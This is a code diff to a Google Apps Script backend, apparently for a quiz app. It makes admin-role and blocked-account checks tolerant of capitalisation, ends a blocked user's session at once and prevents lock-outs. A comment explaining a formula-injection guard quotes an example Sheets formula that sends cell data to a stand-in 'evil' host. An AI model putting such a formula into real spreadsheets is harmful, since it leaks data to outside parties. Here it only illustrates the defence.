@@ -9,7 +9,7 @@
  */
 // Build/version stamp (v3.48, QA F-14) — keep in sync with APP_VERSION in
 // index.html and the newest CHANGELOG.md entry; reported by ?type=diagnose.
-const APP_VERSION_ = "3.62";
+const APP_VERSION_ = "3.63";
 function doGet(e) {
   if (e && e.parameter && e.parameter.type) return ridHandle_(e);
   return HtmlService.createHtmlOutputFromFile('index')
@@ -155,6 +155,11 @@ function handleRequest(e) {
 
     // --- HELPERS ---
     function em_(v) { return String(v || "").trim().toLowerCase(); }
+    // v3.63: sheet values typed by hand — accept any capitalisation / stray spaces.
+    function isAdminRole_(v) { return /^admin(istrator)?$/i.test(String(v || "").trim()); }
+    function isBlocked_(v) { return String(v || "").trim().toLowerCase() === "blocked"; }
+    // AdminSettings Status: Inactive / Disabled / Blocked / Removed switches that admin row off.
+    function adminRowOn_(row) { return isAdminRole_(row[3]) && !/^(inactive|disabled|blocked|removed|revoked)$/i.test(String(row[2] || "").trim()); }
     // Formula-injection guard (v3.47): any user-supplied text starting with
     // = + - @ would be executed by Sheets (e.g. =IMAGE("https://evil/?"&A2)
     // leaks data when an admin opens the sheet). A leading apostrophe stores
@@ -362,11 +367,11 @@ function handleRequest(e) {
       for (let j = 1; j < adminData.length; j++) {
         if (em_(adminData[j][0]) === email) {
           adminPass = String(adminData[j][5] === undefined || adminData[j][5] === null ? "" : adminData[j][5]);
-          if (adminData[j][3] === "Admin") sheetAdmin = true;
+          if (adminRowOn_(adminData[j])) sheetAdmin = true;
         }
       }
       const userPass = verifyRow ? String(verifyRow[14] === undefined || verifyRow[14] === null ? "" : verifyRow[14]) : "";
-      const admin = sheetAdmin || (verifyRow && verifyRow[9] === "Admin") || isSuperAdmin(email);
+      const admin = sheetAdmin || (verifyRow && isAdminRole_(verifyRow[9])) || isSuperAdmin(email);
       return { admin: !!admin, adminPass: adminPass, userPass: userPass, hasPassword: adminPass !== "" || userPass !== "" };
     }
 
@@ -386,11 +391,11 @@ function handleRequest(e) {
       if (!email || !token) return false;
       const adminData = sheets.admin.getDataRange().getValues();
       for (let i = 1; i < adminData.length; i++) {
-        if (em_(adminData[i][0]) === email && adminData[i][4] === token && adminData[i][3] === "Admin") return true;
+        if (em_(adminData[i][0]) === email && adminData[i][4] === token && adminRowOn_(adminData[i]) && !verifyBlocked_(email)) return true;
       }
       const verifyData = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < verifyData.length; i++) {
-        if (em_(verifyData[i][0]) === email && verifyData[i][4] === token && verifyData[i][9] === "Admin") return true;
+        if (em_(verifyData[i][0]) === email && verifyData[i][4] === token && isAdminRole_(verifyData[i][9]) && !isBlocked_(verifyData[i][6])) return true;
       }
       // v3.62: a super admin (fixed list in isSuperAdmin) with a valid session is
       // always an admin, even if their sheet row still says "User".
@@ -401,7 +406,12 @@ function handleRequest(e) {
       if (!email || !token) return false;
       const rowIdx = getUserRow(email);
       if (rowIdx === -1) return false;
-      return sheets.verify.getDataRange().getValues()[rowIdx - 1][4] === token;
+      const row = sheets.verify.getDataRange().getValues()[rowIdx - 1];
+      return row[4] === token && !isBlocked_(row[6]); // v3.63: blocked = no access, even mid-session
+    }
+    function verifyBlocked_(email) {
+      const rowIdx = getUserRow(email);
+      return rowIdx !== -1 && isBlocked_(sheets.verify.getDataRange().getValues()[rowIdx - 1][6]);
     }
 
     function isSuperAdmin(email) {
@@ -504,11 +514,22 @@ function handleRequest(e) {
       if (sRow > 0) {
         const sv = vAll[sRow - 1];
         if (sv[4] && String(sv[4]) === String(e.parameter.token)) {
+          // v3.63: blocking (button or typing "Blocked" in column G) ends the session
+          // on the next request — before, a blocked student stayed signed in up to 30 days.
+          if (isBlocked_(sv[6])) {
+            if (locked) {
+              sheets.verify.getRange(sRow, 5).setValue("");
+              sheets.verify.getRange(sRow, 8).setValue("No");
+              const ad0 = sheets.admin.getDataRange().getValues();
+              for (let k = 1; k < ad0.length; k++) if (em_(ad0[k][0]) === e.parameter.email) sheets.admin.getRange(k + 1, 5).setValue("");
+            }
+            return sendJSON({ success: false, sessionExpired: true, blocked: true, message: "🚫 This account has been blocked, so your session has ended. Contact support@aushadhi.cprecnepal.org.np if this is a mistake." });
+          }
           const lt = sv[11] ? new Date(sv[11]).getTime() : NaN;
           const age = Date.now() - lt;
           // The admin sheet is only consulted when the age is between the two limits.
           const expired = !isNaN(lt) && (age > SESSION_MS_USER_ || (age > SESSION_MS_ADMIN_ &&
-            (sv[9] === "Admin" || isSuperAdmin(e.parameter.email) || adminAuthInfo_(e.parameter.email, sv).admin)));
+            (isAdminRole_(sv[9]) || isSuperAdmin(e.parameter.email) || adminAuthInfo_(e.parameter.email, sv).admin)));
           if (isNaN(lt)) {
             if (locked) sheets.verify.getRange(sRow, 12).setValue(new Date()); // pre-v3.51 session: start the clock now
           } else if (expired) {
@@ -605,6 +626,7 @@ function handleRequest(e) {
             const cfg = premiumCfg_(), acc = accessOf_(em_(email)), adm = isAdmin(email, token);
             return {
               access: accessIso_(acc), accessAdmin: adm,
+              role: adm ? "Admin" : "User", // v3.63: the app follows role changes made in the sheet
               premium: { sets: Object.keys(cfg.sets).length, materials: Object.keys(cfg.materials).length, live: cfg.live },
               liveLocked: cfg.live && !adm && !(acc.live > Date.now())
             };
@@ -868,7 +890,7 @@ function handleRequest(e) {
       for (let i = 1; i < rows.length; i++) {
         if (em_(rows[i][0]) === email) {
           foundRow = i + 1;
-          if (rows[i][6] === "Blocked") isBlocked = true;
+          if (isBlocked_(rows[i][6])) isBlocked = true;
           break;
         }
       }
@@ -967,8 +989,8 @@ function handleRequest(e) {
       for (let i = 1; i < rows.length; i++) {
         if (em_(rows[i][0]) === email) {
           foundRowIdx = i + 1;
-          if (rows[i][6] === "Blocked") return sendJSON({ success: false, message: "🚫 Account is blocked." });
-          role = rows[i][9] || "User";
+          if (isBlocked_(rows[i][6])) return sendJSON({ success: false, message: "🚫 Account is blocked." });
+          role = isAdminRole_(rows[i][9]) ? "Admin" : "User"; // v3.63: "admin", "ADMIN " … all count
           fullName = rows[i][10] || fullName;
           avatar = rows[i][15] || "";
           break;
@@ -1262,7 +1284,7 @@ function handleRequest(e) {
         account: {
           email: vr[0], status: vr[2], role: vr[9] || "User", fullName: vr[10] || "", phone: vr[16] || "", college: vr[17] || "",
           hasAvatar: !!vr[15], hasPassword: !!vr[14], authenticatorEnabled: !!totpSecretOf_(vr),
-          lastVerified: iso_(vr[3]), loginCount: vr[5] || 0, blocked: vr[6] === "Blocked",
+          lastVerified: iso_(vr[3]), loginCount: vr[5] || 0, blocked: isBlocked_(vr[6]),
           lastActive: iso_(vr[12]), referralCode: vr[18] || "", peopleYouReferred: Number(vr[19]) || 0
         },
         quizHistory: [], referredBy: "", registration: null, activity: []
@@ -1409,7 +1431,7 @@ function handleRequest(e) {
       const rows = sheets.verify.getDataRange().getValues();
       const users = rows.slice(1).map(r => ({
         email: r[0], status: r[2], verifiedOn: r[3] ? new Date(r[3]).toLocaleString() : "",
-        isBlocked: r[6] === "Blocked", loginCount: r[5] || 0, activeStatus: r[7] === "Yes" ? "Online" : "Offline",
+        isBlocked: isBlocked_(r[6]), loginCount: r[5] || 0, activeStatus: r[7] === "Yes" ? "Online" : "Offline",
         currentActivity: r[8] || "Idle", role: r[9] || "User", fullName: r[10] || "",
         loginTime: r[11] ? new Date(r[11]).toLocaleString() : "", lastActive: r[12] ? new Date(r[12]).toLocaleString() : "", duration: r[13] || "--",
         avatar: r[15] || ""
@@ -1420,10 +1442,13 @@ function handleRequest(e) {
     if (type === "toggleBlock") {
       const { email, token, targetEmail } = e.parameter;
       if (!isAdmin(email, token)) return sendJSON({ success: false, message: "Unauthorized" });
+      // v3.63: blocking now ends the session at once, so guard against lock-outs
+      if (isSuperAdmin(targetEmail)) return sendJSON({ success: false, message: "Super admin accounts can't be blocked." });
+      if (targetEmail === email) return sendJSON({ success: false, message: "You can't block your own account." });
       const rows = sheets.verify.getDataRange().getValues();
       for (let i = 1; i < rows.length; i++) {
         if (em_(rows[i][0]) === targetEmail) {
-          const newVal = (rows[i][6] === "Blocked") ? "" : "Blocked";
+          const newVal = isBlocked_(rows[i][6]) ? "" : "Blocked";
           sheets.verify.getRange(i + 1, 7).setValue(newVal);
           audit_(email, newVal ? "blockUser" : "unblockUser", targetEmail, "");
           return sendJSON({ success: true, blocked: newVal });
